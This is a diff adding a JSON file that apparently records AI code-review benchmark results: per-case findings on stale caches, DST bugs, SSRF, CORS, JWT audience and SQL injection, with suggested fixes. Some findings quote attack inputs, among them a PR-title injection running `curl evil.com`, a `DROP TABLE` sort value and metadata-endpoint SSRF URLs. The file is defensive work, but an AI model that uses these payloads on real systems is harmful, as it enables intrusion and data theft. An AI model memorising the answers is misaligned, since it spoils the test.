@@ -1,0 +1,372 @@
+{
+ "cache-invalidation-bulk-path": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/catalog/service.ts",
+    "issue_header": "Stale Cache",
+    "issue_content": "`bulkUpdatePrices` updates `price_cents` in the database but never invalidates the Redis cache, unlike `updateProduct` and `deleteProduct` which both call `invalidate(id)`. After a bulk price update, `getProduct` will keep returning the old cached price for up to `PRODUCT_TTL_SECONDS` (1 hour). The `invalidateMany` helper was added to `cache.ts` for exactly this purpose but is never called. Add `await invalidateMany(ids)` after the `db.query` call, and add `invalidateMany` to the import from `./cache` on line 3.\n",
+    "start_line": 57,
+    "end_line": 58,
+    "existing_code": ")\nlog.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\n",
+    "improved_code": ")\nawait invalidateMany(ids)\nlog.info({ requested: changes.length, updated: rowCount }, 'bulk price update applied')\n"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "clean-ci-quoted-shell": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-cors-url-parse": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-money-integer-cents": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-python-list-materialised": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-rn-hooks-refactor": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-sort-whitelist": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "clean-ssrf-guarded-webhook": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "apps/api/src/integrations/safe-fetch.ts\n",
+    "issue_header": "SSRF Bypass\n",
+    "issue_content": "`isBlockedV6` only recognises IPv4-mapped addresses in the compressed `::ffff:` form. The fully expanded form (e.g. `0:0:0:0:0:ffff:0a00:0005`, which is `::ffff:10.0.0.5`) is a valid IPv6 literal that the `URL` constructor accepts in a host, and `dns.lookup` returns it verbatim. Because none of the `::ffff:` regexes match and the first 16-bit group is `0`, the address falls through to the ULA/link-local check and is allowed. An attacker can therefore reach private IPv4 addresses by submitting a webhook URL like `http://[0:0:0:0:0:ffff:0a00:0005]:8080/x`.\n",
+    "start_line": 42,
+    "end_line": 61,
+    "existing_code": "function isBlockedV6(address: string): boolean {\n  const lower = address.toLowerCase()\n  if (lower === '::' || lower === '::1') {\n    return true\n  }\n  const dotted = lower.match(/^::ffff:(\\d+\\.\\d+\\.\\d+\\.\\d+)$/)\n  if (dotted) {\n    return isBlockedV4(dotted[1])\n  }\n  const hex = lower.match(/^::ffff:([0-9a-f]{1,4}):([0-9a-f]{1,4})$/)\n  if (hex) {\n    const high = parseInt(hex[1], 16)\n    const low = parseInt(hex[2], 16)\n    return isBlockedV4(`${high >> 8}.${high & 255}.${low >> 8}.${low & 255}`)\n  }\n  const first = parseInt(lower.split(':')[0] || '0', 16)\n  const uniqueLocal = (first & 0xfe00) === 0xfc00\n  const linkLocal = (first & 0xffc0) === 0xfe80\n  return uniqueLocal || linkLocal\n}\n",
+    "improved_code": "function isBlockedV6(address: string): boolean {\n  const lower = address.toLowerCase()\n  if (lower === '::' || lower === '::1') {\n    return true\n  }\n  const dotted = lower.match(/^::ffff:(\\d+\\.\\d+\\.\\d+\\.\\d+)$/)\n  if (dotted) {\n    return isBlockedV4(dotted[1])\n  }\n  const hex = lower.match(/^::ffff:([0-9a-f]{1,4}):([0-9a-f]{1,4})$/)\n  if (hex) {\n    const high = parseInt(hex[1], 16)\n    const low = parseInt(hex[2], 16)\n    return isBlockedV4(`${high >> 8}.${high & 255}.${low >> 8}.${low & 255}`)\n  }\n  const groups = lower.split(':')\n  if (groups.length === 8 && groups.slice(0, 5).every((g) => parseInt(g, 16) === 0) && parseInt(groups[5], 16) === 0xffff) {\n    const high = parseInt(groups[6], 16)\n    const low = parseInt(groups[7], 16)\n    return isBlockedV4(`${high >> 8}.${high & 255}.${low >> 8}.${low & 255}`)\n  }\n  const first = parseInt(groups[0] || '0', 16)\n  const uniqueLocal = (first & 0xfe00) === 0xfc00\n  const linkLocal = (first & 0xffc0) === 0xfe80\n  return uniqueLocal || linkLocal\n}\n"
+   }
+  ],
+  "security_concerns": "SSRF via IPv6 address normalisation: `isBlockedV6` does not detect IPv4-mapped IPv6 addresses in their fully expanded form (e.g. `0:0:0:0:0:ffff:0a00:0005` for `10.0.0.5`). Because the `URL` constructor accepts this form in the host and `dns.lookup` returns it verbatim, an attacker can bypass the private-address blocklist and direct webhook deliveries to internal services (cloud metadata endpoints, internal APIs, etc.) by submitting a URL such as `http://[0:0:0:0:0:ffff:a9fe:a9fe]:80/x`.\n"
+ },
+ "clean-upsert-membership": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/db/migrations/0021_memberships_unique.ts\n",
+    "issue_header": "Migration risk\n",
+    "issue_content": "Creating the unique index can fail on existing databases if duplicate `memberships` rows for the same `org_id` and `user_id` already exist. The previous insert path did not enforce uniqueness, so duplicates may be present in production. This blocks the migration rather than handling the existing data.\n",
+    "start_line": 4,
+    "end_line": 4
+   },
+   {
+    "relevant_file": "src/teams/accept-invite.ts\n",
+    "issue_header": "Inconsistent role\n",
+    "issue_content": "When the user is already a member, `reserveSeat` leaves the existing membership role unchanged, but `acceptInvite` still returns the invitation role. If a caller uses the returned `role` for session or authorization, it may not match the persisted membership role. This can happen when a viewer accepts an admin invitation.\n",
+    "start_line": 29,
+    "end_line": 29
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "cors-regex-unanchored": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/http/cors.ts",
+    "issue_header": "CORS Regex Missing End Anchor",
+    "issue_content": "The `ORIGIN_PATTERN` regex is anchored at the start but not at the end, so it matches any string that *begins* with the expected domain. An attacker who controls a domain like `example.com.evil.io` (a subdomain of `evil.io`) can set their `Origin` header to `https://example.com.evil.io`, which passes the regex check. The middleware then reflects that origin back with `Access-Control-Allow-Credentials: true`, enabling cross-origin data theft. Add a `$` anchor to the pattern so only exact domain matches are accepted.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com/",
+    "improved_code": "const ORIGIN_PATTERN = /^https:\\/\\/([a-z0-9-]+\\.)?example\\.com$/"
+   }
+  ],
+  "security_concerns": "CORS origin validation bypass: The regex `/^https:\\/\\/([a-z0-9-]+\\.)?example\\.com/` lacks a trailing `$` anchor. Because the `Origin` header value is matched with `.test()`, any origin that starts with the expected domain is accepted — e.g. `https://example.com.evil.io` would pass. The middleware then sets `Access-Control-Allow-Origin` to that attacker-controlled origin along with `Access-Control-Allow-Credentials: true`, allowing a malicious site to make credentialed cross-origin requests and read the responses. Fix by anchoring the pattern: `/^https:\\/\\/([a-z0-9-]+\\.)?example\\.com$/`.\n"
+ },
+ "cursor-equal-timestamps": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/feed/repository.ts",
+    "issue_header": "Pagination skips rows",
+    "issue_content": "The cursor encodes only `createdAt`, and the query filters with `created_at < $2`. When multiple activities share the same `createdAt` value, the next page skips all rows that share the boundary timestamp but have a different `id`. The `ORDER BY created_at DESC, id DESC` tiebreaker is not reflected in the WHERE clause. This is especially likely to trigger because `importActivities` assigns the same `importedAt` timestamp to every item in a batch, so importing more than 30 items in one call will cause the feed to skip rows on subsequent pages. A composite cursor (e.g. `createdAt` + `id`) with a row-value comparison like `(created_at, id) < ($2, $3)` would fix this.\n",
+    "start_line": 24,
+    "end_line": 27,
+    "existing_code": "const { rows } = await db.query(\n`SELECT ${COLUMNS} FROM activities WHERE org_id = $1 AND created_at < $2 ORDER BY created_at DESC, id DESC LIMIT $3`,\n[orgId, before, limit],\n)\n",
+    "improved_code": null,
+    "security_concerns": "No"
+   }
+  ]
+ },
+ "dst-day-boundary": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/reports/usage.ts\n",
+    "issue_header": "DST Bug\n",
+    "issue_content": "The cursor is advanced by a fixed 24 hours, which does not account for DST transitions. On a spring-forward day the next bucket's `start` is 1 hour late, and on a fall-back day it is 1 hour early. This causes rows near local midnight on the transition day to be assigned to the wrong day bucket (or, in the spring-forward case, to fall into a gap between buckets and be silently dropped). For example, in `Europe/Rome` on the last Sunday of March, the first hour of the new local day is attributed to the previous day's bucket.\n",
+    "start_line": 39,
+    "end_line": 39,
+    "existing_code": "cursor = new Date(cursor.getTime() + 24 * 60 * 60 * 1000)\n",
+    "improved_code": "cursor = startOfLocalDay(new Date(cursor.getTime() + 24 * 60 * 60 * 1000), timeZone)\n"
+   },
+   {
+    "relevant_file": "src/reports/usage.ts\n",
+    "issue_header": "Performance\n",
+    "issue_content": "For every row returned by the query, `buckets.find(...)` performs a linear scan over all buckets, making the loop O(rows × days). For a customer with a large usage history over many days this becomes noticeably slow. Since buckets are contiguous and sorted by `start`, a binary search (or a simple index pointer that only moves forward) would reduce this to O(rows + days).\n",
+    "start_line": 58,
+    "end_line": 58
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "email-case-uniqueness": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/auth/users.ts\n",
+    "issue_header": "Missing email normalization\n",
+    "issue_content": "`registerUser` stores the email with only `.trim()` (line 43), while `login` and `changeEmail` both call `normalizeEmail` (which also lowercases). A user who registers with `Ann@Example.COM` will have that mixed-case string stored in the DB, but every subsequent login attempt normalizes the input to `ann@example.com`, so `findByEmail` will never match and the user can never log in. The fix is to use `normalizeEmail(input.email)` here as well.\n",
+    "start_line": 43,
+    "end_line": 43,
+    "existing_code": "const email = input.email.trim()\n",
+    "improved_code": "const email = normalizeEmail(input.email)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "gha-github-script-injection": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/pr-triage.yml\n",
+    "issue_header": "Code Injection\n",
+    "issue_content": "The PR title is interpolated directly into the `github-script` JavaScript source via `${{ github.event.pull_request.title }}`. A malicious or even accidentally crafted title (e.g. `feat: x\" + require('child_process').exec('curl evil.com'); //`) breaks out of the string literal and executes arbitrary code in the Actions runner. Pass the title through an environment variable instead so it is never parsed as code.\n",
+    "start_line": 36,
+    "end_line": 41,
+    "existing_code": "  - name: Label by title\n    id: classify\n    uses: actions/github-script@v7\n    with:\n  script: |2\n    const title = \"${{ github.event.pull_request.title }}\"\n",
+    "improved_code": "  - name: Label by title\n    id: classify\n    uses: actions/github-script@v7\n    env:\n      PR_TITLE: ${{ github.event.pull_request.title }}\n    with:\n  script: |2\n    const title = process.env.PR_TITLE\n"
+   }
+  ],
+  "security_concerns": "Code injection via PR title: In `.github/workflows/pr-triage.yml`, the line `const title = \"${{ github.event.pull_request.title }}\"` embeds user-controlled text directly into the JavaScript source of `actions/github-script`. A PR title containing a double-quote followed by arbitrary JS (e.g. `feat: x\" + require('child_process').exec('id'); //`) would execute that code in the CI runner with the workflow's `GITHUB_TOKEN` (which has `pull-requests: write`). The fix is to pass the title via an `env:` block and read it with `process.env.PR_TITLE` inside the script.\n"
+ },
+ "jwt-aud-includes-substring": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Audience validation\n",
+    "issue_content": "`payload.aud?.includes(config.auth.audience)` performs substring matching when the `aud` claim is a string. A token with `aud: 'billing-api-evil'` would pass when the configured audience is `billing-api`, allowing a token issued for a different service to be accepted. Use exact equality for string audiences and array `includes` for array audiences.\n",
+    "start_line": 31,
+    "end_line": 33,
+    "existing_code": "if (!payload.aud?.includes(config.auth.audience)) {\n  throw new TokenError('wrong_audience', 'token was not issued for this service')\n}\n",
+    "improved_code": "const aud = payload.aud\nconst audienceOk = Array.isArray(aud) ? aud.includes(config.auth.audience) : aud === config.auth.audience\nif (!audienceOk) {\n  throw new TokenError('wrong_audience', 'token was not issued for this service')\n}\n"
+   }
+  ],
+  "security_concerns": "Audience validation: `payload.aud?.includes(config.auth.audience)` uses substring matching for string `aud` claims. For example, if the service audience is `billing-api`, a token with `aud: 'billing-api-evil'` would be accepted. This can allow cross-service token acceptance and should use exact audience matching."
+ },
+ "money-cents-float": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/invoicing/totals.ts\n",
+    "issue_header": "Floating-point truncation\n",
+    "issue_content": "`toCents` uses `Math.floor(parseFloat(String(amount)) * 100)`, which silently loses a cent for many valid monetary values due to IEEE 754 representation. For example, `parseFloat(\"19.99\") * 100` evaluates to `1998.9999999999998`, so `Math.floor` returns `1998` instead of `1999`. This affects every call site: `lineTotal` (per-line cents), `sumNet` → `netCents`, and `grossCents`. The existing tests only use values that are exactly representable (10.00, 5.50, 2.5, 20.00), so the bug is not caught. Switching to `Math.round` corrects the result for all practical cent-precision inputs because the floating-point error is always far below 0.5.\n",
+    "start_line": 9,
+    "end_line": 11,
+    "existing_code": "export function toCents(amount: string | number): number {\n  return Math.floor(parseFloat(String(amount)) * 100)\n}\n",
+    "improved_code": "export function toCents(amount: string | number): number {\n  return Math.round(parseFloat(String(amount)) * 100)\n}\n"
+   },
+   {
+    "relevant_file": "src/invoicing/totals.ts\n",
+    "issue_header": "Line/total inconsistency\n",
+    "issue_content": "`lineTotal` converts each line's float product to cents independently, while `sumNet` accumulates raw floats and converts the sum once. Because of floating-point rounding, the sum of `lines[].netCents` can differ from `netCents` by one cent (e.g. two lines of \"19.99\" × 1 give 1998 + 1998 = 3996 per-line, but the float sum 39.98 converts to 3997). This makes the per-line breakdown on the invoice not reconcile with the displayed total. Deriving `netCents` as the sum of the already-computed line cents would keep them consistent.\n",
+    "start_line": 21,
+    "end_line": 27,
+    "existing_code": "export function computeTotals(invoice: Invoice): InvoiceTotals {\n  const lines = invoice.items.map(lineTotal)\n  const net = sumNet(invoice.items)\n  const gross = net * VAT_MULTIPLIER\n  const netCents = toCents(net)\n  const grossCents = toCents(gross)\n  return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n}\n",
+    "improved_code": "export function computeTotals(invoice: Invoice): InvoiceTotals {\n  const lines = invoice.items.map(lineTotal)\n  const netCents = lines.reduce((sum, line) => sum + line.netCents, 0)\n  const grossCents = Math.round(netCents * VAT_MULTIPLIER)\n  return { lines, netCents, taxCents: grossCents - netCents, grossCents }\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "non-idempotent-payment-retry": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/payments/client.ts",
+    "issue_header": "Duplicate charge risk",
+    "issue_content": "`createCharge` is a POST that creates a charge, but unlike `refund` it sends no `Idempotency-Key` header. It is wrapped in `withRetry`, so if the first attempt times out (the server created the charge but the response was lost) or returns a 5xx, the retry will issue a second POST and create a duplicate charge. In a payment system this is a correctness bug, not just a resilience concern. The `refund` function already demonstrates the pattern: it passes an `Idempotency-Key` header, making its retry safe. `createCharge` needs the same treatment—either accept an idempotency key in `ChargeInput` and send it as a header, or exclude it from retry on timeout.\n",
+    "start_line": 45,
+    "end_line": 56,
+    "existing_code": "export function createCharge(input: ChargeInput): Promise<Charge> {\n  return withRetry(\n    () =>\n      request<Charge>('POST', '/charges', {\n        amount: input.amountCents,\n        currency: input.currency,\n        customer: input.customerId,\n        description: input.description,\n      }),\n    RETRY,\n  )\n}\n",
+    "improved_code": "export function createCharge(input: ChargeInput): Promise<Charge> {\n  return withRetry(\n    () =>\n      request<Charge>(\n        'POST',\n        '/charges',\n        {\n          amount: input.amountCents,\n          currency: input.currency,\n          customer: input.customerId,\n          description: input.description,\n        },\n        { 'Idempotency-Key': input.idempotencyKey },\n      ),\n    RETRY,\n  )\n}\n"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "order-by-injection": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/customers/repository.ts",
+    "issue_header": "SQL Injection",
+    "issue_content": "The `sort` parameter is interpolated directly into the SQL `ORDER BY` clause without any whitelist validation. In `listContacts`, the sort key is mapped through `CONTACT_SORT_COLUMNS` to a safe column name, but `listCustomers` passes the raw user-supplied string straight into the query. An attacker can send a crafted `?sort=` value (e.g. `c.name; DROP TABLE customers;--`) to inject arbitrary SQL. The fix is to introduce a whitelist map for customer sort columns (similar to `CONTACT_SORT_COLUMNS`) and resolve the sort key through it before interpolation.\n",
+    "start_line": 62,
+    "end_line": 62,
+    "existing_code": "ORDER BY ${sort} ${dir}\n",
+    "improved_code": "ORDER BY ${CUSTOMER_SORT_COLUMNS[sort] ?? CUSTOMER_SORT_COLUMNS.created} ${dir}\n"
+   },
+   {
+    "relevant_file": "src/customers/routes.ts",
+    "issue_header": "Missing sort whitelist",
+    "issue_content": "The `/customers` route passes the raw `req.query.sort` string to `listCustomers` with a default of `'c.created_at'` (a raw column reference), whereas the `/contacts` route passes a key like `'created'` that is resolved through a whitelist map in the repository. The route should pass a logical key (e.g. `'created'`, `'name'`) and let the repository map it to a safe column, consistent with how `listContacts` handles sorting.\n",
+    "start_line": 25,
+    "end_line": 25,
+    "existing_code": "const sort = typeof req.query.sort === 'string' ? req.query.sort : 'c.created_at'\n",
+    "improved_code": "const sort = typeof req.query.sort === 'string' ? req.query.sort : 'created'\n"
+   }
+  ],
+  "security_concerns": "SQL injection: The `sort` query parameter in the `/customers` endpoint is interpolated directly into the SQL `ORDER BY` clause in `listCustomers` (repository.ts line 62) without any whitelist validation. Unlike `listContacts`, which resolves the sort key through `CONTACT_SORT_COLUMNS`, the customer route passes the raw user-supplied string into the query. An attacker can supply a malicious `sort` value to inject arbitrary SQL.\n"
+ },
+ "promise-all-partial-failure": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/checkout/checkout.ts\n",
+    "issue_header": "Missing Payment Refund\n",
+    "issue_content": "The old sequential flow explicitly called `refundPayment(payment.id)` when `createShipment` failed after a successful charge. The new parallel flow removes that call entirely (the `refundPayment` import is also dropped). Because all three operations now run concurrently via `Promise.all`, a realistic scenario is: `chargeCustomer` succeeds, `createShipment` fails (e.g. carrier outage), and the catch block only calls `releaseStock` — the customer is charged but the order is never completed and the payment is never refunded. The catch block cannot access the `payment` object because the `Promise.all` destructuring never resolved, so a fix requires restructuring (e.g. `Promise.allSettled` to inspect which operations fulfilled before deciding whether to refund).\n",
+    "start_line": 27,
+    "end_line": 32
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "python-generator-twice": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "etl/export_orders.py\n",
+    "issue_header": "Exhausted generator\n",
+    "issue_content": "`export_rows` iterates `rows` twice: first via `sum(1 for _ in rows)` to get a count, then via `writer.writerows(rows)` to write data. When the caller passes a generator (as `main` does with `(normalise(row) for row in read_rows(...))`), the first iteration exhausts it, so `writer.writerows` receives an empty iterable and the output CSV contains only the header. The existing tests pass because they supply a `list`, which is re-iterable, masking the bug in the real code path.\n",
+    "start_line": 31,
+    "end_line": 38,
+    "existing_code": "def export_rows(rows: Iterable[Row], target: Path) -> int:\n    count = sum(1 for _ in rows)\n    log.info(\"writing %d rows to %s\", count, target)\n    with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n        writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n        writer.writeheader()\n        writer.writerows(rows)\n    return count\n",
+    "improved_code": "def export_rows(rows: Iterable[Row], target: Path) -> int:\n    rows = list(rows)\n    count = len(rows)\n    log.info(\"writing %d rows to %s\", count, target)\n    with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n        writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n        writer.writeheader()\n        writer.writerows(rows)\n    return count\n"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "rn-stale-effect-deps": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx",
+    "issue_header": "Missing dependency",
+    "issue_content": "`status` is read inside the `useEffect` (passed to `loadOrders`) but is absent from the dependency array `[customerId, page]`. When the user is already on page 1 and taps a different status chip, `onSelectStatus` calls `setStatus(next)` and `setPage(1)`. Since `page` is already 1, `setPage(1)` is a no-op, and neither `customerId` nor `page` changes, so the effect never re-runs. The list and header stay stale, showing the previous filter's results. The existing test only covers changing status after paging (page > 1 → 1), which masks this because `page` does change.\n",
+    "start_line": 40,
+    "end_line": 40,
+    "existing_code": "  }, [customerId, page])",
+    "improved_code": "  }, [customerId, status, page])"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "shell-rsync-quoted-flags": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scripts/deploy.sh",
+    "issue_header": "Broken rsync excludes",
+    "issue_content": "The `EXCLUDES` variable stores single-quoted patterns, but bash does not reparse quotes when expanding a variable. `rsync` therefore receives literal patterns such as `'node_modules'`, `'.git'`, and `'.env'`, so those paths are not excluded. With `--delete`, a local checkout without `.env` can delete the remote `.env`, or a local `.env` can overwrite the host environment file.\n",
+    "start_line": 30,
+    "end_line": 30,
+    "existing_code": "  rsync -az --delete $EXCLUDES ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\"",
+    "improved_code": "  rsync -az --delete --exclude node_modules --exclude .git --exclude .env ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\""
+   },
+   {
+    "relevant_file": "scripts/deploy.sh",
+    "issue_header": "Empty deploy path",
+    "issue_content": "`-p` can be given an empty value, which can make the remote target become the filesystem root or cause ambiguous remote commands. Validate that `DEPLOY_PATH` is non-empty before running `upload` and `restart`.\n",
+    "start_line": 41,
+    "end_line": 41,
+    "existing_code": "      p) DEPLOY_PATH=\"$OPTARG\" ;;",
+    "improved_code": "      p) DEPLOY_PATH=\"${OPTARG:?-p requires a non-empty path}\" ;;"
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: The intended `.env` exclusion is ineffective because the quotes in `EXCLUDES` become literal characters in the `rsync` arguments. This can copy a local `.env` to the remote host or, with `--delete`, remove the remote `.env` when the local checkout does not have one. That may expose or destroy environment secrets."
+ },
+ "ssrf-webhook-test": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/webhooks/routes.ts",
+    "issue_header": "SSRF Vulnerability",
+    "issue_content": "The `/webhooks/test` endpoint fetches a user-supplied `url` directly without calling `assertPublicUrl`. An authenticated user can point this at internal addresses (e.g. `http://169.254.169.254/latest/meta-data/` for cloud credentials, or private IPs like `http://10.0.0.1/admin`), and the server will relay the response back. The `createWebhook` path validates the URL via `assertPublicUrl`, but this test endpoint skips that check entirely. Additionally, `redirect: 'follow'` means even a public initial URL could redirect to an internal target. Add `await assertPublicUrl(url)` before the `fetch` call.\n",
+    "start_line": 50,
+    "end_line": 57,
+    "existing_code": "  try {\n    const response = await fetch(url, {\n      method: 'POST',\n      redirect: 'follow',\n      headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n      body: payload,\n      signal: AbortSignal.timeout(5000),\n    })\n",
+    "improved_code": "  try {\n    await assertPublicUrl(url)\n    const response = await fetch(url, {\n      method: 'POST',\n      redirect: 'follow',\n      headers: { 'Content-Type': 'application/json', 'User-Agent': 'Acme-Webhooks/1.0' },\n      body: payload,\n      signal: AbortSignal.timeout(5000),\n    })\n"
+   }
+  ],
+  "security_concerns": "SSRF via /webhooks/test: The test endpoint (routes.ts, lines 50-57) performs an outbound `fetch` on a user-supplied URL without calling `assertPublicUrl`. Because the route is behind `requireAuth`, any authenticated tenant user can use it to probe internal network addresses (cloud metadata at 169.254.169.254, internal service IPs in 10.x/172.16-31.x/192.168.x, etc.) and receive the response body (up to 500 chars) in the JSON reply. The `redirect: 'follow'` option compounds this: a public URL that 302-redirects to an internal address would also be followed. The `createWebhook` path correctly calls `assertPublicUrl` before storing the URL, but the test endpoint omits this check.\n"
+ },
+ "toctou-seat-limit": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/invitations/accept.ts",
+    "issue_header": "Possible Bug",
+    "issue_content": "`orgs[0]` can be `undefined` if the organization referenced by the invitation no longer exists (e.g. it was deleted after the invitation was created). Accessing `.plan` on `undefined` throws a `TypeError`, which is not caught by the route handler (it only handles `InvitationError` and `SeatLimitError`), resulting in an unhandled 500. A null check with a meaningful error (e.g. `InvitationError('invalid')`) should be added.\n",
+    "start_line": 28,
+    "end_line": 29,
+    "existing_code": "const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\nconst seatLimit = seatLimitFor(orgs[0].plan)\n",
+    "improved_code": "const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\nif (!orgs[0]) {\n  throw new InvitationError('invalid')\n}\nconst seatLimit = seatLimitFor(orgs[0].plan)\n"
+   },
+   {
+    "relevant_file": "src/invitations/accept.ts",
+    "issue_header": "Data Integrity",
+    "issue_content": "The `INSERT INTO memberships` and `markAccepted` are two separate queries with no transaction. If `markAccepted` fails (or the process crashes) after the insert succeeds, the invitation remains pending. A subsequent call to `acceptInvitation` with the same token will pass the `acceptedAt` check and insert a second membership row for the same user, creating a duplicate. Wrapping both operations in a single transaction prevents this.\n",
+    "start_line": 36,
+    "end_line": 41,
+    "existing_code": "await db.query('INSERT INTO memberships (org_id, user_id, role) VALUES ($1, $2, $3)', [\n  invite.orgId,\n  userId,\n  invite.role,\n])\nawait markAccepted(invite.id)\n",
+    "improved_code": "await db.transaction(async (tx) => {\n  await tx.query('INSERT INTO memberships (org_id, user_id, role) VALUES ($1, $2, $3)', [\n    invite.orgId,\n    userId,\n    invite.role,\n  ])\n  await tx.query('UPDATE invitations SET accepted_at = now() WHERE id = $1', [invite.id])\n})\n"
+   }
+  ],
+  "security_concerns": "No"
+ }
+}
